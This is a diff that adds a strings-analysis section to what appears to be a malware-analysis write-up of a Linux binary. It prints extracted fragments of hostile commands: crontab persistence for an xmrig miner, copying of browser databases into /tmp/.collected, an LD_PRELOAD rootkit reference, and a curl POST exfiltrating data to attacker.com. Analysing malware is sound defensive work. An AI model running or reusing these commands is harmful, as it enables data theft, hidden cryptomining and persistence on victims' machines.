@@ -27,7 +27,49 @@ SSDeep:
 File Entopy: 6.2642
 Sections: 31
 </pre>
+<p>Next I analyized the String ouput and the following strings came back as suspicious:</p>
+<pre>
+This analysis shows strings matching suspicious patterns. 
+Active patterns (11 loaded from interesting_patterns.json): 
+- URLs - Executables - Registry Keys - Registry Paths - Network Paths - IP Addresses - Email Addresses - Linux Paths - Sensitive Keywords - SQL Commands - Shell Commands 
 
+[+] 7-bit ASCII (s) - Found 15 interesting strings: 
+1. /tmp/.xmATUSH 
+2. /.bash_h 
+3. #!/bin/b 
+4. n/bash 
+5. _ZZZ\ZZX\ZZ^\ZZ\\ZZR\ZZP\ZZV\ZZT\ZZJ\ZZH\ZZN\ZZL\ZZB\ZZ@\ZZF\ZZD\ZZz\ZZx\ZZ~\ZZ|\ZZr\ZZp\ZZv\ZZt\ZZj\ZZh\ZZn\ZZl\ZZb\ZZ`\ZZf\ZZd\ZZ 
+6. ~WZZZZZq[ZZZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZZZZZZZZZ/tmp/.xmrig/mine/tmp/.xmrig/conf{"pool":"[pool.minexmr.com:4444](http://pool.minexmr.com:4444/)","wallet":"attackacker_wallet"} 
+7. (crontab -l 2>/dev/null; echo "@reboot /tmp/.xmrig/miner") | cro/tmp/.collected 
+8. /tmp/.collected/lected/history_ 
+9. /.mozilla/firefo -name "*.sqlite" -exec cp {} /tmp/.collected/browsers/ \; 2>/de/.config/google-/tmp/.rootkit_maLD_PRELOAD rootkit would be installed at /lib/.libprocesshider.sConfiguration: /etc/ld.so.preloa/tmp/.callback.s# Network callbacurl -X POST -d @/tmp/.collected http://attacker.com:8080/exfil il 2>/dev/null 
+10. chmod +x /tmp/.cmp/.callback.sh 
+11. ev/null; echo "0 * * * * /tmp/.callback.sh") | ch") | crontab - 
+12. .shstrtab 
+13. .rela.plt 
+14. .plt.got 
+15. .got.plt 
+
+[+] 8-bit ASCII (S) - Found 15 interesting strings: 
+1. H�/tmp/.xmATUSH��� 
+2. H�/.bash_h�/ 
+3. H�#!/bin/b�# 
+4. H�n/bash 
+5. _ZZ:_ZZ8_ZZ>_ZZ<_ZZ2_ZZ0_ZZ6_ZZ4_ZZ*_ZZ(_ZZ._ZZ,_ZZ"_ZZ _ZZ&_ZZ$_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZ�_ZZZ\ZZX\ZZ^\ZZ\\ZZR\ZZP\ZZV\ZZT\ZZJ\ZZH\ZZN\ZZL\ZZB\ZZ@\ZZF\ZZD\ZZz\ZZx\ZZ~\ZZ|\ZZr\ZZp\ZZv\ZZt\ZZj\ZZh\ZZn\ZZl\ZZb\ZZ`\ZZf\ZZd\ZZ 
+6.ZZZZZ�~WZZZZZjZZZZZZZZZZZZZZZRZZZZZZZZZZZZZZZx[ZZ[ZZZjZZZZZZZZZZZZZZZ�~WZZZZZ}ZZZZZZZZZZZZZZZ[ZZZZZZZ[ZZZZZZZ[ZZZYZZZZZZZZZZZZZZZZZZZ�~WZZZZZq[ZZZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZZZZZZZZZ/tmp/.xmrig/mine/tmp/.xmrig/conf{"pool":"[pool.minexmr.com:4444](http://pool.minexmr.com:4444/)","wallet":"attackacker_wallet"} 
+7. (crontab -l 2>/dev/null; echo "@reboot /tmp/.xmrig/miner") | cro/tmp/.collected 
+8. /tmp/.collected/lected/history_ 
+9. /.mozilla/firefo -name "*.sqlite" -exec cp {} /tmp/.collected/browsers/ \; 2>/de/.config/google-/tmp/.rootkit_maLD_PRELOAD rootkit would be installed at /lib/.libprocesshider.sConfiguration: /etc/ld.so.preloa/tmp/.callback.s# Network callbacurl -X POST -d @/tmp/.collected http://attacker.com:8080/exfil il 2>/dev/null 
+10. chmod +x /tmp/.cmp/.callback.sh 
+11. ev/null; echo "0 * * * * /tmp/.callback.sh") | ch") | crontab - 
+12. .shstrtab 
+13. .rela.plt 
+14. .plt.got 
+15. .got.plt 
+
+[+] Total interesting strings found: 30
+
+</pre>
 
 
 
